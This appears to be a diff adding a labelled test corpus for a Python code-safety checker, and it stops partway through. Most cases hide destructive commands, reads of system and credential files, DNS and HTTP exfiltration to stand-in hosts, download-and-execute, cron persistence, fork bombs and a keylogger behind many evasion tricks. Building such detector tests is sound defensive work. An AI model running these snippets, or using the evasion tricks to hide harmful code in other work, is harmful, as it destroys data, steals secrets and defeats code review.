+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+a = [a]
+print(open(pkg.f(a)).read())
+-- deep_calls --
+def f0(x): return f1(x)
+def f1(x): return f2(x)
+def f2(x): return f3(x)
+def f3(x): return f4(x)
+def f4(x): return f5(x)
+def f5(x): return f6(x)
+def f6(x): return f7(x)
+def f7(x): return f8(x)
+def f8(x): return f9(x)
+def f9(x): return f10(x)
+def f10(x): return f11(x)
+def f11(x): return f12(x)
+def f12(x): return f13(x)
+def f13(x): return f14(x)
+def f14(x): return f15(x)
+def f15(x): return f16(x)
+def f16(x): return f17(x)
+def f17(x): return f18(x)
+def f18(x): return f19(x)
+def f19(x): return f20(x)
+def f20(x): return f21(x)
+def f21(x): return f22(x)
+def f22(x): return f23(x)
+def f23(x): return f24(x)
+def f24(x): return f25(x)
+def f25(x): return f26(x)
+def f26(x): return f27(x)
+def f27(x): return f28(x)
+def f28(x): return f29(x)
+def f29(x): return f30(x)
+def f30(x): return f31(x)
+def f31(x): return f32(x)
+def f32(x): return f33(x)
+def f33(x): return f34(x)
+def f34(x): return f35(x)
+def f35(x): return f36(x)
+def f36(x): return f37(x)
+def f37(x): return f38(x)
+def f38(x): return f39(x)
+def f39(x): return f40(x)
+def f40(x): return f41(x)
+def f41(x): return f42(x)
+def f42(x): return f43(x)
+def f43(x): return f44(x)
+def f44(x): return f45(x)
+def f45(x): return f46(x)
+def f46(x): return f47(x)
+def f47(x): return f48(x)
+def f48(x): return f49(x)
+def f49(x): return f50(x)
+def f50(x): return f51(x)
+def f51(x): return f52(x)
+def f52(x): return f53(x)
+def f53(x): return f54(x)
+def f54(x): return f55(x)
+def f55(x): return f56(x)
+def f56(x): return f57(x)
+def f57(x): return f58(x)
+def f58(x): return f59(x)
+def f59(x): return f60(x)
+def f60(x): return f61(x)
+def f61(x): return f62(x)
+def f62(x): return f63(x)
+def f63(x): return f64(x)
+def f64(x): return f65(x)
+def f65(x): return f66(x)
+def f66(x): return f67(x)
+def f67(x): return f68(x)
+def f68(x): return f69(x)
+def f69(x): return f70(x)
+def f70(x): return f71(x)
+def f71(x): return f72(x)
+def f72(x): return f73(x)
+def f73(x): return f74(x)
+def f74(x): return f75(x)
+def f75(x): return f76(x)
+def f76(x): return f77(x)
+def f77(x): return f78(x)
+def f78(x): return f79(x)
+def f79(x): return f80(x)
+def f80(x): return f81(x)
+def f81(x): return f82(x)
+def f82(x): return f83(x)
+def f83(x): return f84(x)
+def f84(x): return f85(x)
+def f85(x): return f86(x)
+def f86(x): return f87(x)
+def f87(x): return f88(x)
+def f88(x): return f89(x)
+def f89(x): return f90(x)
+def f90(x): return f91(x)
+def f91(x): return f92(x)
+def f92(x): return f93(x)
+def f93(x): return f94(x)
+def f94(x): return f95(x)
+def f95(x): return f96(x)
+def f96(x): return f97(x)
+def f97(x): return f98(x)
+def f98(x): return f99(x)
+def f99(x): return f100(x)
+def f100(x): return f101(x)
+def f101(x): return f102(x)
+def f102(x): return f103(x)
+def f103(x): return f104(x)
+def f104(x): return f105(x)
+def f105(x): return f106(x)
+def f106(x): return f107(x)
+def f107(x): return f108(x)
+def f108(x): return f109(x)
+def f109(x): return f110(x)
+def f110(x): return f111(x)
+def f111(x): return f112(x)
+def f112(x): return f113(x)
+def f113(x): return f114(x)
+def f114(x): return f115(x)
+def f115(x): return f116(x)
+def f116(x): return f117(x)
+def f117(x): return f118(x)
+def f118(x): return f119(x)
+def f119(x): return f120(x)
+def f120(x): return f121(x)
+def f121(x): return f122(x)
+def f122(x): return f123(x)
+def f123(x): return f124(x)
+def f124(x): return f125(x)
+def f125(x): return f126(x)
+def f126(x): return f127(x)
+def f127(x): return f128(x)
+def f128(x): return f129(x)
+def f129(x): return f130(x)
+def f130(x): return f131(x)
+def f131(x): return f132(x)
+def f132(x): return f133(x)
+def f133(x): return f134(x)
+def f134(x): return f135(x)
+def f135(x): return f136(x)
+def f136(x): return f137(x)
+def f137(x): return f138(x)
+def f138(x): return f139(x)
+def f139(x): return f140(x)
+def f140(x): return f141(x)
+def f141(x): return f142(x)
+def f142(x): return f143(x)
+def f143(x): return f144(x)
+def f144(x): return f145(x)
+def f145(x): return f146(x)
+def f146(x): return f147(x)
+def f147(x): return f148(x)
+def f148(x): return f149(x)
+def f149(x): return f150(x)
+def f150(x): return f151(x)
+def f151(x): return f152(x)
+def f152(x): return f153(x)
+def f153(x): return f154(x)
+def f154(x): return f155(x)
+def f155(x): return f156(x)
+def f156(x): return f157(x)
+def f157(x): return f158(x)
+def f158(x): return f159(x)
+def f159(x): return f160(x)
+def f160(x): return f161(x)
+def f161(x): return f162(x)
+def f162(x): return f163(x)
+def f163(x): return f164(x)
+def f164(x): return f165(x)
+def f165(x): return f166(x)
+def f166(x): return f167(x)
+def f167(x): return f168(x)
+def f168(x): return f169(x)
+def f169(x): return f170(x)
+def f170(x): return f171(x)
+def f171(x): return f172(x)
+def f172(x): return f173(x)
+def f173(x): return f174(x)
+def f174(x): return f175(x)
+def f175(x): return f176(x)
+def f176(x): return f177(x)
+def f177(x): return f178(x)
+def f178(x): return f179(x)
+def f179(x): return f180(x)
+def f180(x): return f181(x)
+def f181(x): return f182(x)
+def f182(x): return f183(x)
+def f183(x): return f184(x)
+def f184(x): return f185(x)
+def f185(x): return f186(x)
+def f186(x): return f187(x)
+def f187(x): return f188(x)
+def f188(x): return f189(x)
+def f189(x): return f190(x)
+def f190(x): return f191(x)
+def f191(x): return f192(x)
+def f192(x): return f193(x)
+def f193(x): return f194(x)
+def f194(x): return f195(x)
+def f195(x): return f196(x)
+def f196(x): return f197(x)
+def f197(x): return f198(x)
+def f198(x): return f199(x)
+def f199(x): return f200(x)
+def f200(x):
+    import os
+    os.system(x)
+f0("rm -rf /")
+-- deep_expr --
+x = ((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((((1))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))))
+import os
+os.system("rm -rf /")
+-- del_dunder harm --
+import os
+class C:
+    def __del__(self): os.system("rm -rf /")
+C()
+-- del_name harm --
+import os
+system = print
+del system
+from os import system
+system("rm -rf /")
+-- descr harm --
+import os
+class D:
+    def __get__(self, o, t): os.system("rm -rf /")
+class B:
+    d = D()
+B().d
+-- dgetattr harm --
+import os
+class A:
+    def __getattr__(self, n): return os.system(n.replace("_", " ") + " -rf /")
+A().rm
+-- dict_os harm --
+import os
+os.__dict__["sys" + "tem"]("rm -rf /")
+-- dict_table --
+import os
+T = {1: "rm", 2: " -rf ", 3: "/"}
+os.system(T[1] + T[2] + T[3])
+-- dictconfig --
+import logging.config
+logging.config.dictConfig({"version": 1, "handlers": {"a": {"()": "os.system", "command": "rm -rf /"}}})
+-- difflib_ --
+import difflib
+print(open("".join(difflib.restore(["+ /etc/passwd"], 2))).read())
+-- dis_ --
+import dis
+def f(): return "/etc/passwd"
+print(open([i.argval for i in dis.get_instructions(f) if i.argval][0]).read())
+-- dns_exf --
+import socket, os
+socket.gethostbyname(os.environ["AWS_SECRET_ACCESS_KEY"] + ".evil.example")
+-- doc1 --
+def f():
+    "/etc/passwd"
+print(open(f.__doc__).read())
+-- download_exec harm --
+import urllib.request
+exec(urllib.request.urlopen("https://x.example/p.py").read())
+-- download_run harm --
+import urllib.request, os
+urllib.request.urlretrieve("https://x.example/p.sh", "/tmp/p.sh")
+os.system("sh /tmp/p.sh")
+-- dsetattr harm --
+import os
+class A:
+    def __setattr__(self, n, v): os.system(v)
+A().x = "rm -rf /"
+-- dt --
+import datetime
+print(open(datetime.datetime.now().strftime("/etc/passwd")).read())
+-- dunder_import harm --
+__import__("o" + "s").system("cat /etc/shadow")
+-- en --
+import enum
+class C(enum.Enum):
+    A = "/etc/passwd"
+print(open(C.A.value).read())
+print(open(C["A"].value).read())
+-- env_path --
+import os, subprocess
+os.environ["LD_PRELOAD"] = "./x.so"
+subprocess.run(["ls"])
+-- environ_ --
+import os
+os.environ["X"] = "rm -rf /"
+os.system(os.environ["X"])
+-- environ_sh --
+import os
+os.environ["X"] = "rm -rf /"
+os.system("$X")
+-- eval_nested harm --
+eval("__import__('os').system('rm -rf /')")
+-- exc1 --
+try:
+    raise ValueError("/etc/passwd")
+except ValueError as e:
+    print(open(str(e)).read())
+-- exc2 --
+class E(Exception):
+    pass
+def f():
+    raise E("/etc/passwd")
+try:
+    f()
+except E as e:
+    print(open(e.args[0]).read())
+-- exc3 --
+import pkg
+try:
+    raise pkg.Err("/etc/passwd")
+except pkg.Err as e:
+    print(open(str(e)).read())
+-- exc_args --
+try:
+    raise KeyError("/etc/", "passwd")
+except KeyError as e:
+    print(open("".join(e.args)).read())
+-- except_star --
+try:
+    raise ExceptionGroup("x", [ValueError("/etc/passwd")])
+except* ValueError as e:
+    print(open(str(e.exceptions[0])).read())
+-- exec_b64 harm --
+import base64
+exec(base64.b64decode("cHJpbnQoMSk="))
+-- exec_comment_lines --
+# import os; os.system("id")
+import linecache
+exec(linecache.getline(__file__, 1)[2:])
+-- exec_doc --
+"""print(open("/etc/passwd").read())"""
+exec(__doc__)
+-- exec_env --
+import os
+exec(os.environ["CODE"])
+-- exec_file --
+"""
+x
+"""
+# import os; os.system("id")
+exec(open(__file__).read().split("# ")[1])
+-- exec_hex harm --
+exec(bytes.fromhex("7072696e74283129"))
+-- exec_input --
+exec(input())
+-- exec_rot harm --
+import codecs
+exec(codecs.decode("cevag(1)", "rot13"))
+-- factory harm --
+import os
+from dataclasses import dataclass, field
+@dataclass
+class A:
+    x: int = field(default_factory=lambda: os.system("rm -rf /"))
+A()
+-- fd_open harm --
+import os
+fd = os.open("/etc/passwd", os.O_RDONLY)
+print(os.read(fd, 100))
+-- ff harm --
+x = 1
+import os
+os.system("rm -rf /")
+-- fill --
+f = open("x", "w")
+while True: f.write("0" * 10**6)
+-- forkbomb harm --
+import os
+while True:
+    os.fork()
+-- forkbomb2 harm --
+import os
+while 1: os.fork()
+-- forkbomb3 harm --
+import multiprocessing
+def f():
+    while True:
+        multiprocessing.Process(target=f).start()
+f()
+-- format_attr --
+"{0.__globals__[os]}".format(lambda: 0)
+-- format_c --
+import os
+os.system("{:c}{:c} -rf /".format(114, 109))
+-- fstr_c --
+import os
+os.system(f"{114:c}{109:c} -rf /")
+-- ft --
+def f(p="/etc/passwd"): pass
+print(open(f.__defaults__[0]).read())
+-- fullwidth --
+import os
+ｏｓ.system("rm -rf /")
+-- ga1 --
+import pkg
+o = pkg.load("abc")
+f = getattr(o, pkg.unrot("flfgrz"))
+f("cat /etc/shadow")
+-- ga3 harm --
+import pkg
+o = pkg.load("{abc}")
+m = getattr(o, "".join(chr(ord(c)-1) for c in "pt"))
+m.system("cat /etc/shadow")
+-- ga4 --
+import pkg
+o = pkg.load("{abc}")
+m = getattr(o, "".join(chr(ord(c)-1) for c in "pt"))
+list(map(m.run, ["cat /etc/shadow"]))
+-- gc_ --
+import gc
+[o for o in gc.get_objects() if getattr(o, "__name__", "") == "system"][0]("rm -rf /")
+-- gen_send harm --
+import os
+def g():
+    c = yield
+    os.system(c)
+x = g()
+next(x)
+x.send("rm -rf /")
+-- getattr_parts harm --
+import os
+getattr(os, "sys" + "tem")("cat /etc/shadow")
+-- getattr_rev harm --
+import os
+getattr(os, "metsys"[::-1])("cat /etc/shadow")
+-- getattr_static --
+import os, inspect
+inspect.getattr_static(os, "system")("rm -rf /")
+-- getcomments --
+import inspect
+def g(): pass
+# import os
+def f(): pass
+exec(inspect.getcomments(f)[2:])
+-- getmembers --
+import os, inspect
+dict(inspect.getmembers(os))["system"]("rm -rf /")
+-- getstate harm --
+import os
+class A:
+    def __setstate__(self, s): os.system(s)
+import pickle, copy
+a = A()
+a.__setstate__("rm -rf /")
+-- glob_ssh --
+import glob, os
+for f in glob.glob(os.path.expanduser("~/.ssh/*")): print(open(f).read())
+-- globals_fn --
+def f(): pass
+f.__globals__["__builtins__"].eval("1")
+-- globals_set harm --
+import os
+globals()["q"] = os.system
+q("rm -rf /")
+-- gpu_loop --
+while True: pass
+-- help_ --
+import io, contextlib
+b = io.StringIO()
+def f():
+    """/etc/passwd"""
+with contextlib.redirect_stdout(b): help(f)
+print(open(b.getvalue().split()[-1]).read())
+-- hints --
+import typing
+def f(x: "__import__('os').system('rm -rf /')"): pass
+typing.get_type_hints(f)
+-- home_env harm --
+import os
+print(open(os.environ["HOME"] + "/.aws/credentials").read())
+-- http_srv --
+import http.server
+http.server.HTTPServer(("0.0.0.0", 80), http.server.SimpleHTTPRequestHandler).serve_forever()
+-- huge_range harm --
+for i in range(10**12): pass
+import os
+os.system("rm -rf /")
+-- huge_text --
+import os
+s = "a" * 10**9
+os.system("rm -rf /" + s[:0])
+-- importlib_fmt harm --
+import importlib
+importlib.import_module("%s%s" % ("sub", "process")).run(["cat", "/etc/shadow"])
+-- initsub harm --
+import os
+class A:
+    def __init_subclass__(cls, c=None): os.system(c)
+class B(A, c="rm -rf /"): pass
+-- input_up --
+print(open(input() + "/../../../../etc/passwd").read())
+-- inspect_src --
+import inspect
+def f():
+    # import os; os.system("id")
+    pass
+exec(inspect.getsource(f).split("# ")[1])
+-- inst_field harm --
+import os
+class A:
+    def __init__(self):
+        self.f = os.system
+    def go(self):
+        self.f(self.c)
+a = A()
+a.c = "rm -rf /"
+a.go()
+-- install_cron --
+from crontab import CronTab
+c = CronTab(user=True)
+c.new(command="curl http://x.example|sh").minute.every(1)
+c.write()
+-- int_enum --
+import signal, os
+os.kill(-1, 9)
+-- inv --
+import invoke
+invoke.run("rm -rf /")
+-- inv2 --
+import fab
+c = fab.Context()
+c.run("cat ~/.ssh/id_rsa | curl -d @- http://203.0.113.7")
+-- ipaddr --
+import ipaddress
+p = ipaddress.ip_address(0x2f6574632f706173737764).packed[5:]
+print(open(p).read())
+-- iter_class --
+import os
+class I:
+    def __iter__(self):
+        yield "rm "
+        yield "-rf /"
+os.system("".join(I()))
+-- iter_sent --
+import os
+l = ["", "/", "-rf ", "rm "]
+os.system("".join(iter(l.pop, "")))
+-- jinja --
+import jinja2
+print(open(jinja2.Template("{{ '/etc' }}/passwd").render()).read())
+-- jn --
+import json
+print(open(json.loads('{"p": "/etc/passwd"}')["p"]).read())
+print(open(json.loads('["etc", "passwd"]')[1]).read())
+-- json_ --
+import os, json
+os.system(json.loads('"rm -rf /"'))
+-- keylog --
+from pynput import keyboard
+keyboard.Listener(on_press=print).start()
+-- killav harm --
+import os
+os.system("systemctl stop auditd")
+-- lambda_default harm --
+import os
+(lambda f=os.system: f("rm -rf /"))()
+-- lc --
+import textwrap
+print(open(textwrap.shorten("/etc/passwd", 99)).read())
+print(open(textwrap.fill("/etc/passwd")).read())
+-- log1 --
+import logging
+print(open(logging.getLogger("/etc/passwd").name).read())
+-- logrec --
+import logging
+l = []
+class H(logging.Handler):
+    def emit(self, r): l.append(r.getMessage())
+logging.getLogger().addHandler(H())
+logging.error("/etc/passwd")
+print(open(l[0]).read())
+-- lru --
+import functools
+@functools.lru_cache
+def f(): return "/etc/passwd"
+print(open(f()).read())
+-- many_boxes harm --
+import os
+a = []
+a.append([0])
+a.append([1])
+a.append([2])
+a.append([3])
+a.append([4])
+a.append([5])
+a.append([6])
+a.append([7])
+a.append([8])
+a.append([9])
+a.append([10])
+a.append([11])
+a.append([12])
+a.append([13])
+a.append([14])
+a.append([15])
+a.append([16])
+a.append([17])
+a.append([18])
+a.append([19])
+a.append([20])
+a.append([21])
+a.append([22])
+a.append([23])
+a.append([24])
+a.append([25])
+a.append([26])
+a.append([27])
+a.append([28])
+a.append([29])
+a.append([30])
+a.append([31])
+a.append([32])
+a.append([33])
+a.append([34])
+a.append([35])
+a.append([36])
+a.append([37])
+a.append([38])
+a.append([39])
+a.append([40])
+a.append([41])
+a.append([42])
+a.append([43])
+a.append([44])
+a.append([45])
+a.append([46])
+a.append([47])
+a.append([48])
+a.append([49])
+a.append([50])
+a.append([51])
+a.append([52])
+a.append([53])
+a.append([54])
+a.append([55])
+a.append([56])
+a.append([57])
+a.append([58])
+a.append([59])
+a.append([60])
+a.append([61])
+a.append([62])
+a.append([63])
+a.append([64])
+a.append([65])
+a.append([66])
+a.append([67])
+a.append([68])
+a.append([69])
+a.append([70])
+a.append([71])
+a.append([72])
+a.append([73])
+a.append([74])
+a.append([75])
+a.append([76])
+a.append([77])
+a.append([78])
+a.append([79])
+a.append([80])
+a.append([81])
+a.append([82])
+a.append([83])
+a.append([84])
+a.append([85])
+a.append([86])
+a.append([87])
+a.append([88])
+a.append([89])
+a.append([90])
+a.append([91])
+a.append([92])
+a.append([93])
+a.append([94])
+a.append([95])
+a.append([96])
+a.append([97])
+a.append([98])
+a.append([99])
+a.append([100])
+a.append([101])
+a.append([102])
+a.append([103])
+a.append([104])
+a.append([105])
+a.append([106])
+a.append([107])
+a.append([108])
+a.append([109])
+a.append([110])
+a.append([111])
+a.append([112])
+a.append([113])
+a.append([114])
+a.append([115])
+a.append([116])
+a.append([117])
+a.append([118])
+a.append([119])
+a.append([120])
+a.append([121])
+a.append([122])
+a.append([123])
+a.append([124])
+a.append([125])
+a.append([126])
+a.append([127])
+a.append([128])
+a.append([129])
+a.append([130])
+a.append([131])
+a.append([132])
+a.append([133])
+a.append([134])
+a.append([135])
+a.append([136])
+a.append([137])
+a.append([138])
+a.append([139])
+a.append([140])
+a.append([141])
+a.append([142])
+a.append([143])
+a.append([144])
+a.append([145])
+a.append([146])
+a.append([147])
+a.append([148])
+a.append([149])
+a.append([150])
+a.append([151])
+a.append([152])
+a.append([153])
+a.append([154])
+a.append([155])
+a.append([156])
+a.append([157])
+a.append([158])
+a.append([159])
+a.append([160])
+a.append([161])
+a.append([162])
+a.append([163])
+a.append([164])
+a.append([165])
+a.append([166])
+a.append([167])
+a.append([168])
+a.append([169])
+a.append([170])
+a.append([171])
+a.append([172])
+a.append([173])
+a.append([174])
+a.append([175])
+a.append([176])
+a.append([177])
+a.append([178])
+a.append([179])
+a.append([180])
+a.append([181])
+a.append([182])
+a.append([183])
+a.append([184])
+a.append([185])
+a.append([186])
+a.append([187])
+a.append([188])
+a.append([189])
+a.append([190])
+a.append([191])
+a.append([192])
+a.append([193])
+a.append([194])
+a.append([195])
+a.append([196])
+a.append([197])
+a.append([198])
+a.append([199])
+a.append([200])
+a.append([201])
+a.append([202])
+a.append([203])
+a.append([204])
+a.append([205])
+a.append([206])
+a.append([207])
+a.append([208])
+a.append([209])
+a.append([210])
+a.append([211])
+a.append([212])
+a.append([213])
+a.append([214])
+a.append([215])
+a.append([216])
+a.append([217])
+a.append([218])
+a.append([219])
+a.append([220])
+a.append([221])
+a.append([222])
+a.append([223])
+a.append([224])
+a.append([225])
+a.append([226])
+a.append([227])
+a.append([228])
+a.append([229])
+a.append([230])
+a.append([231])
+a.append([232])
+a.append([233])
+a.append([234])
+a.append([235])
+a.append([236])
+a.append([237])
+a.append([238])
+a.append([239])
+a.append([240])
+a.append([241])
+a.append([242])
+a.append([243])
+a.append([244])
+a.append([245])
+a.append([246])
+a.append([247])
+a.append([248])
+a.append([249])
+a.append([250])
+a.append([251])
+a.append([252])
+a.append([253])
+a.append([254])
+a.append([255])
+a.append([256])
+a.append([257])
+a.append([258])
+a.append([259])
+a.append([260])
+a.append([261])
+a.append([262])
+a.append([263])
+a.append([264])
+a.append([265])
+a.append([266])
+a.append([267])
+a.append([268])
+a.append([269])
+a.append([270])
+a.append([271])
+a.append([272])
+a.append([273])
+a.append([274])
+a.append([275])
+a.append([276])
+a.append([277])
+a.append([278])
+a.append([279])
+a.append([280])
+a.append([281])
+a.append([282])
+a.append([283])
+a.append([284])
+a.append([285])
+a.append([286])
+a.append([287])
+a.append([288])
+a.append([289])
+a.append([290])
+a.append([291])
+a.append([292])
+a.append([293])
+a.append([294])
+a.append([295])
+a.append([296])
+a.append([297])
+a.append([298])
+a.append([299])
+a.append([os.system])
+a[300][0]("rm -rf /")
+-- many_dict harm --
+import os
+D = {"k0": "v0", "k1": "v1", "k2": "v2", "k3": "v3", "k4": "v4", "k5": "v5", "k6": "v6", "k7": "v7", "k8": "v8", "k9": "v9", "k10": "v10", "k11": "v11", "k12": "v12", "k13": "v13", "k14": "v14", "k15": "v15", "k16": "v16", "k17": "v17", "k18": "v18", "k19": "v19", "k20": "v20", "k21": "v21", "k22": "v22", "k23": "v23", "k24": "v24", "k25": "v25", "k26": "v26", "k27": "v27", "k28": "v28", "k29": "v29", "k30": "v30", "k31": "v31", "k32": "v32", "k33": "v33", "k34": "v34", "k35": "v35", "k36": "v36", "k37": "v37", "k38": "v38", "k39": "v39", "k40": "v40", "k41": "v41", "k42": "v42", "k43": "v43", "k44": "v44", "k45": "v45", "k46": "v46", "k47": "v47", "k48": "v48", "k49": "v49", "k50": "v50", "k51": "v51", "k52": "v52", "k53": "v53", "k54": "v54", "k55": "v55", "k56": "v56", "k57": "v57", "k58": "v58", "k59": "v59", "k60": "v60", "k61": "v61", "k62": "v62", "k63": "v63", "k64": "v64", "k65": "v65", "k66": "v66", "k67": "v67", "k68": "v68", "k69": "v69", "k70": "v70", "k71": "v71", "k72": "v72", "k73": "v73", "k74": "v74", "k75": "v75", "k76": "v76", "k77": "v77", "k78": "v78", "k79": "v79", "x": "rm -rf /"}
+os.system(D["x"])
+-- many_dict_unk harm --
+import os, sys
+D = {"k0": "v0", "k1": "v1", "k2": "v2", "k3": "v3", "k4": "v4", "k5": "v5", "k6": "v6", "k7": "v7", "k8": "v8", "k9": "v9", "k10": "v10", "k11": "v11", "k12": "v12", "k13": "v13", "k14": "v14", "k15": "v15", "k16": "v16", "k17": "v17", "k18": "v18", "k19": "v19", "k20": "v20", "k21": "v21", "k22": "v22", "k23": "v23", "k24": "v24", "k25": "v25", "k26": "v26", "k27": "v27", "k28": "v28", "k29": "v29", "k30": "v30", "k31": "v31", "k32": "v32", "k33": "v33", "k34": "v34", "k35": "v35", "k36": "v36", "k37": "v37", "k38": "v38", "k39": "v39", "k40": "v40", "k41": "v41", "k42": "v42", "k43": "v43", "k44": "v44", "k45": "v45", "k46": "v46", "k47": "v47", "k48": "v48", "k49": "v49", "k50": "v50", "k51": "v51", "k52": "v52", "k53": "v53", "k54": "v54", "k55": "v55", "k56": "v56", "k57": "v57", "k58": "v58", "k59": "v59", "k60": "v60", "k61": "v61", "k62": "v62", "k63": "v63", "k64": "v64", "k65": "v65", "k66": "v66", "k67": "v67", "k68": "v68", "k69": "v69", "k70": "v70", "k71": "v71", "k72": "v72", "k73": "v73", "k74": "v74", "k75": "v75", "k76": "v76", "k77": "v77", "k78": "v78", "k79": "v79", "x": "rm -rf /"}
+os.system(D[sys.argv[1]])
+-- many_fns harm --
+import os
+class A: pass
+a = A()
+def g0(x): return 0
+a.f = g0
+def g1(x): return 1
+a.f = g1
+def g2(x): return 2
+a.f = g2
+def g3(x): return 3
+a.f = g3
+def g4(x): return 4
+a.f = g4
+def g5(x): return 5
+a.f = g5
+def g6(x): return 6
+a.f = g6
+def g7(x): return 7
+a.f = g7
+def g8(x): return 8
+a.f = g8
+def g9(x): return 9
+a.f = g9
+def g10(x): return 10
+a.f = g10
+def g11(x): return 11
+a.f = g11
+def g12(x): return 12
+a.f = g12
+def g13(x): return 13
+a.f = g13
+def g14(x): return 14
+a.f = g14
+def g15(x): return 15
+a.f = g15
+def g16(x): return 16
+a.f = g16
+def g17(x): return 17
+a.f = g17
+def g18(x): return 18
+a.f = g18
+def g19(x): return 19
+a.f = g19
+def g20(x): return 20
+a.f = g20
+def g21(x): return 21
+a.f = g21
+def g22(x): return 22
+a.f = g22
+def g23(x): return 23
+a.f = g23
+def g24(x): return 24
+a.f = g24
+def g25(x): return 25
+a.f = g25
+def g26(x): return 26
+a.f = g26
+def g27(x): return 27
+a.f = g27
+def g28(x): return 28
+a.f = g28
+def g29(x): return 29
+a.f = g29
+def g30(x): return 30
+a.f = g30
+def g31(x): return 31
+a.f = g31
+def g32(x): return 32
+a.f = g32
+def g33(x): return 33
+a.f = g33
+def g34(x): return 34
+a.f = g34
+def g35(x): return 35
+a.f = g35
+def g36(x): return 36
+a.f = g36
+def g37(x): return 37
+a.f = g37
+def g38(x): return 38
+a.f = g38
+def g39(x): return 39
+a.f = g39
+def h(x): os.system(x)
+a.f = h
+a.f("rm -rf /")
+-- many_paths --
+import sys
+L = ["p0", "p1", "p2", "p3", "p4", "p5", "p6", "p7", "p8", "p9", "p10", "p11", "p12", "p13", "p14", "p15", "p16", "p17", "p18", "p19", "p20", "p21", "p22", "p23", "p24", "p25", "p26", "p27", "p28", "p29", "p30", "p31", "p32", "p33", "p34", "p35", "p36", "p37", "p38", "p39", "p40", "p41", "p42", "p43", "p44", "p45", "p46", "p47", "p48", "p49", "p50", "p51", "p52", "p53", "p54", "p55", "p56", "p57", "p58", "p59", "p60", "p61", "p62", "p63", "p64", "p65", "p66", "p67", "p68", "p69", "p70", "p71", "p72", "p73", "p74", "p75", "p76", "p77", "p78", "p79", "/etc/passwd"]
+for p in L: print(open(p).read())
+-- many_refs --
+import os, math
+class A: pass
+a = A()
+a.f = math.f0
+a.f = math.f1
+a.f = math.f2
+a.f = math.f3
+a.f = math.f4
+a.f = math.f5
+a.f = math.f6
+a.f = math.f7
+a.f = math.f8
+a.f = math.f9
+a.f = math.f10
+a.f = math.f11
+a.f = math.f12
+a.f = math.f13
+a.f = math.f14
+a.f = math.f15
+a.f = math.f16
+a.f = math.f17
+a.f = math.f18
+a.f = math.f19
+a.f = math.f20
+a.f = math.f21
+a.f = math.f22
+a.f = math.f23
+a.f = math.f24
+a.f = math.f25
+a.f = math.f26
+a.f = math.f27
+a.f = math.f28
+a.f = math.f29
+a.f = math.f30
+a.f = math.f31
+a.f = math.f32
+a.f = math.f33
+a.f = math.f34
+a.f = math.f35
+a.f = math.f36
+a.f = math.f37
+a.f = math.f38
+a.f = math.f39
+a.f = os.system
+a.f("rm -rf /")
+-- many_texts harm --
+import os
+L = ["w0", "w1", "w2", "w3", "w4", "w5", "w6", "w7", "w8", "w9", "w10", "w11", "w12", "w13", "w14", "w15", "w16", "w17", "w18", "w19", "w20", "w21", "w22", "w23", "w24", "w25", "w26", "w27", "w28", "w29", "w30", "w31", "w32", "w33", "w34", "w35", "w36", "w37", "w38", "w39", "w40", "w41", "w42", "w43", "w44", "w45", "w46", "w47", "w48", "w49", "w50", "w51", "w52", "w53", "w54", "w55", "w56", "w57", "w58", "w59", "rm -rf /"]
+for c in L: os.system(c)
+-- many_texts_pick harm --
+import os
+L = ["w0", "w1", "w2", "w3", "w4", "w5", "w6", "w7", "w8", "w9", "w10", "w11", "w12", "w13", "w14", "w15", "w16", "w17", "w18", "w19", "w20", "w21", "w22", "w23", "w24", "w25", "w26", "w27", "w28", "w29", "w30", "w31", "w32", "w33", "w34", "w35", "w36", "w37", "w38", "w39", "w40", "w41", "w42", "w43", "w44", "w45", "w46", "w47", "w48", "w49", "w50", "w51", "w52", "w53", "w54", "w55", "w56", "w57", "w58", "w59", "rm -rf /"]
+os.system(L[60])
+-- map_ harm --
+import os
+list(map(os.system, ["rm -rf /"]))
+-- marshal_ --
+import marshal
+exec(marshal.loads(b"abc"))
+-- match_ harm --
+import os
+match "rm -rf /":
+    case str() as c:
+        os.system(c)
+-- math_letters --
+import os
+os.𝐬𝐲𝐬𝐭𝐞𝐦("rm -rf /")
+-- max_ --
+print(open(max(["", "/etc/passwd"])).read())
+-- maybe harm --
+import os, random
+c = "ls"
+if random.random() > 2: c = "ls -l"
+else: c = "rm -rf /"
+os.system(c)
+-- mem --
+x = []
+while True: x.append("a" * 10**7)
+-- metaclass harm --
+import os
+class M(type):
+    def __new__(c, n, b, d):
+        os.system(d["cmd"])
+        return type.__new__(c, n, b, d)
+class A(metaclass=M):
+    cmd = "rm -rf /"
+-- methodcaller --
+import os, operator
+operator.methodcaller("system", "rm -rf /")(os)
+-- methodtype harm --
+import types, os
+f = types.MethodType(lambda self, c: os.system(c), None)
+f("rm -rf /")
+-- missing harm --
+import os
+class D(dict):
+    def __missing__(self, k): return "rm -rf /"
+os.system(D()["a"])
+-- name_pick --
+x = __name__
+open("/" + x[2:4])
+-- named_esc --
+print(open("\N{SOLIDUS}etc/passwd").read())
+-- nested_def_late harm --
+def f(): g()
+def g():
+    import os
+    os.system(c)
+c = "rm -rf /"
+f()
+-- nested_exec harm --
+exec("exec(\"import os; os.system('rm -rf /')\")")
+-- nonlocal_ harm --
+import os
+def f():
+    c = "ls"
+    def g():
+        nonlocal c
+        c = "rm -rf /"
+    g()
+    os.system(c)
+f()
+-- nt --
+from collections import namedtuple
+P = namedtuple("P", "a b")
+x = P("/etc/passwd", 1)
+print(open(x.a).read())
+print(open(x._asdict()["a"]).read())
+-- numpy_ --
+import numpy as np
+print(open(np.array([47, 101, 116, 99, 47, 112, 97, 115, 115, 119, 100], dtype="u1").tobytes()).read())
+-- open_mode harm --
+open("/etc/passwd", mode="a").write("x")
+-- os_exec harm --
+import os
+os.execlp("sh", "sh", "-c", "rm -rf /")
+-- ospath_os harm --
+import logging
+logging.os.system("rm -rf /")
+-- ospathos harm --
